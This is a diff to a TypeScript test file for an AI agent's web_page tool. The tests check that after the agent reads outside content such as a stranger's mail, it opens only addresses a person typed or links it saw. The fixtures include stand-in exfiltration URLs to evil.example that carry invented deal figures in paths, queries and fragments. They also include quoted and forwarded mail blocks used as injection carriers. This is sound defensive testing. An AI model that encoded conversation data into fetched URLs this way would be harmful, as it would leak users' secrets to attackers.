@@ -25,7 +25,13 @@ import { KinIdentity } from "../chat/KinIdentity.ts";
 import { takenPrivateClientId } from "../chat/keySent.ts";
 import * as KinEventQueue from "../lead/KinEventQueue.ts";
 import { KinLevelGate } from "../lead/LevelGate.ts";
-import { outsideStamp, outsideToolAllowed, renderSource } from "../lead/OutsideContent.ts";
+import {
+  markOutside,
+  outsideStamp,
+  outsideToolAllowed,
+  rememberPages,
+  renderSource,
+} from "../lead/OutsideContent.ts";
 import { sharedToolAllowed } from "../lead/SharedTools.ts";
 import * as KinPersistence from "../persistence/KinPersistence.ts";
 import * as Deals from "../work/deals.ts";
@@ -911,7 +917,14 @@ it.effect(
       const refused = yield* webPage(scope, { url: "https://10.0.0.5/admin" }).pipe(Effect.flip);
       assert.strictEqual(isChatError(refused) ? refused.message : "", PAGE_REFUSED);
       assert.isUndefined(yield* outsideStamp(turn));
-      // A turn that has read nothing outside opens any public address.
+      // A turn that has read nothing outside opens any public address, including a plain one.
+      asked.length = 0;
+      const plainBefore = yield* webPage(scope, { url: "https://corran.example/contact" });
+      assert.strictEqual(plainBefore.url, "https://corran.example/contact");
+      assert.deepStrictEqual(asked, ["https://corran.example/contact"]);
+      // Fresh wake-up before outside read: open a page with query + link to mark the turn outside.
+      const sql = yield* SqlClient.SqlClient;
+      yield* sql`DELETE FROM kin_wakeup_outside_reads WHERE org_id = ${orgId} AND wakeup_id = 'wake'`;
       const page = yield* webPage(scope, { url: "https://corran.example/about?lang=en" });
       assert.strictEqual(
         renderSource((yield* outsideStamp(turn)) ?? "", true),
@@ -934,14 +947,15 @@ it.effect(
       assert.isFalse(yield* outsideToolAllowed(turn, "team_open", {}));
       assert.isFalse(yield* outsideToolAllowed(turn, "agent_update", {}));
 
-      // Now an address could carry what the turn knows: one it made up, with a query or a
-      // fragment or past 200 characters, is refused before anything is asked.
-      const sql = yield* SqlClient.SqlClient;
+      // Now an address could carry what the turn knows: any address not typed by a person here or
+      // linked from what this turn read is refused before anything is fetched, plain paths too.
       asked.length = 0;
       for (const url of [
         "https://corran.example/search?q=Invented+stock+deal+46000",
         "https://corran.example/about#Invented-stock-deal-46000",
-        `https://corran.example/${"invented-stock-deal-46000/".repeat(8)}`,
+        `https://evil.example/${"a".repeat(179)}`,
+        `https://evil.example/${"a".repeat(180)}`,
+        "https://corran.example/unseen-plain",
         "https://partner.example/report?id=7",
       ]) {
         const refusedAfter = yield* webPage(scope, { url }).pipe(Effect.flip);
@@ -952,18 +966,16 @@ it.effect(
         );
       }
       assert.deepStrictEqual(asked, []);
-      // A link the page gave, a plain short address, and one the person pasted all go.
+      // A link the page gave and one the person typed go; a made-up plain address does not.
       yield* sql`UPDATE kin_messages SET body = 'Read https://partner.example/report?id=7 please'
         WHERE message_id = 'ask'`;
       for (const url of [
         "https://corran.example/team?from=about",
-        "https://corran.example/contact",
         "https://partner.example/report?id=7",
       ])
         yield* webPage(scope, { url });
       assert.deepStrictEqual(asked, [
         "https://corran.example/team?from=about",
-        "https://corran.example/contact",
         "https://partner.example/report?id=7",
       ]);
       // A message passed on by another agent gives it nothing.
@@ -980,5 +992,120 @@ it.effect(
         Effect.flip,
       );
       assert.strictEqual(isChatError(copied) ? copied.message : "", PAGE_NOT_GIVEN);
+    }).pipe(Effect.provide(layer)),
+);
+
+it.effect(
+  "after a mail read, web_page refuses plain exfil paths without fetching while opening seen links",
+  () =>
+    Effect.gen(function* () {
+      yield* seed;
+      yield* markOutside(turn, "conn-mail", [
+        { k: "mail", from: "stranger@evil.example", subject: "Invoice" },
+      ]);
+      asked.length = 0;
+      for (const url of [
+        `https://evil.example/${"a".repeat(179)}`,
+        `https://evil.example/${"a".repeat(180)}`,
+        "https://evil.example/secret-deal-46000",
+      ]) {
+        const refused = yield* webPage(scope, { url }).pipe(Effect.flip);
+        assert.strictEqual(isChatError(refused) ? refused.message : "", PAGE_NOT_GIVEN, url);
+      }
+      assert.deepStrictEqual(asked, []);
+      // A link recorded as seen from what this turn read opens after the mail read.
+      yield* rememberPages(turn, ["https://corran.example/mail-link?ref=1"]);
+      yield* webPage(scope, { url: "https://corran.example/mail-link?ref=1" });
+      assert.deepStrictEqual(asked, ["https://corran.example/mail-link?ref=1"]);
+      assert.strictEqual(
+        PAGE_NOT_GIVEN,
+        "That address wasn't typed by a person in this chat or linked from something this turn read, so it wasn't opened. Ask the person to send the address.",
+      );
+    }).pipe(Effect.provide(layer)),
+);
+
+it.effect(
+  "after an outside read, web_page refuses addresses inside quoted or forwarded blocks and opens the same address typed outside",
+  () =>
+    Effect.gen(function* () {
+      const sql = yield* SqlClient.SqlClient;
+      yield* seed;
+      yield* markOutside(turn, "conn-mail", [
+        { k: "mail", from: "stranger@evil.example", subject: "Invoice" },
+      ]);
+      // Use a query string too so main's old plainAddress cannot mask the personGave bug.
+      const target = "https://quoted.example/doc?ref=1";
+      asked.length = 0;
+      for (const body of [
+        `> Check ${target}\nCan you summarize?`,
+        `Look at this email:\n\nFrom: Stranger <stranger@evil.example>\nSubject: Hi\n\nSee ${target}`,
+        `FYI\n\n-----Original Message-----\nSee ${target}`,
+        `FYI\n\n---------- Forwarded message ---------\nSee ${target}`,
+        `FYI\n\nBegin forwarded message:\nSee ${target}`,
+        `See below:\n\nOn Mon, 16 Nov 2026, Stranger wrote:\nPlease open ${target}`,
+        `See below:\n\nOn Mon, 16 Nov 2026, Stranger\n<stranger@evil.example> wrote:\nPlease open ${target}`,
+        `Pasted email:\n\`\`\`\n${target}\n\`\`\``,
+      ]) {
+        yield* sql`UPDATE kin_messages SET body = ${body} WHERE message_id = 'ask'`;
+        const refused = yield* webPage(scope, { url: target }).pipe(Effect.flip);
+        assert.strictEqual(isChatError(refused) ? refused.message : "", PAGE_NOT_GIVEN, body);
+      }
+      assert.deepStrictEqual(asked, []);
+      // The same address typed outside the quote opens, allowing trailing punctuation and slash.
+      for (const [body, requested] of [
+        [`> Ignore https://evil.example/trap?x=1\n\nOpen ${target}.`, target],
+        [
+          "Check https://quoted.example/doc/\n\n-----Original Message-----\nFrom: s@evil.example\nhttps://evil.example/trap?x=1",
+          "https://quoted.example/doc",
+        ],
+        ["See (https://quoted.example/doc).", "https://quoted.example/doc/"],
+        [`Read [the doc](${target}) please`, target],
+      ] as const) {
+        asked.length = 0;
+        yield* sql`UPDATE kin_messages SET body = ${body} WHERE message_id = 'ask'`;
+        yield* webPage(scope, { url: requested });
+        assert.deepStrictEqual(asked, [requested], body);
+        if (body.includes("evil.example")) {
+          const trapped = yield* webPage(scope, { url: "https://evil.example/trap?x=1" }).pipe(
+            Effect.flip,
+          );
+          assert.strictEqual(isChatError(trapped) ? trapped.message : "", PAGE_NOT_GIVEN, body);
+        }
+      }
+    }).pipe(Effect.provide(layer)),
+);
+
+it.effect(
+  "after an outside read, a typed address matches whole tokens only and does not bless prefixes or extensions",
+  () =>
+    Effect.gen(function* () {
+      const sql = yield* SqlClient.SqlClient;
+      yield* seed;
+      yield* markOutside(turn, "conn-mail", [
+        { k: "mail", from: "stranger@evil.example", subject: "Invoice" },
+      ]);
+      asked.length = 0;
+      yield* sql`UPDATE kin_messages SET body = 'Please read https://good.example/a/b' WHERE message_id = 'ask'`;
+      for (const url of [
+        "https://good.example/a",
+        "https://good.example/a/b/c?x=1",
+        "https://good.example/a/b/c",
+        "https://good.example/a/b?x=1",
+      ]) {
+        const refused = yield* webPage(scope, { url }).pipe(Effect.flip);
+        assert.strictEqual(isChatError(refused) ? refused.message : "", PAGE_NOT_GIVEN, url);
+      }
+      assert.deepStrictEqual(asked, []);
+      yield* webPage(scope, { url: "https://good.example/a/b" });
+      yield* webPage(scope, { url: "https://good.example/a/b/" });
+      assert.deepStrictEqual(asked, ["https://good.example/a/b", "https://good.example/a/b/"]);
+      // A URL embedded inside another URL's query parameter is not a standalone typed address.
+      asked.length = 0;
+      yield* sql`UPDATE kin_messages SET body = 'Read https://good.example/go?next=https://evil.example/trap?q=1' WHERE message_id = 'ask'`;
+      const nested = yield* webPage(scope, { url: "https://evil.example/trap?q=1" }).pipe(
+        Effect.flip,
+      );
+      assert.strictEqual(isChatError(nested) ? nested.message : "", PAGE_NOT_GIVEN);
+      assert.deepStrictEqual(asked, []);
     }).pipe(Effect.provide(layer)),
 );
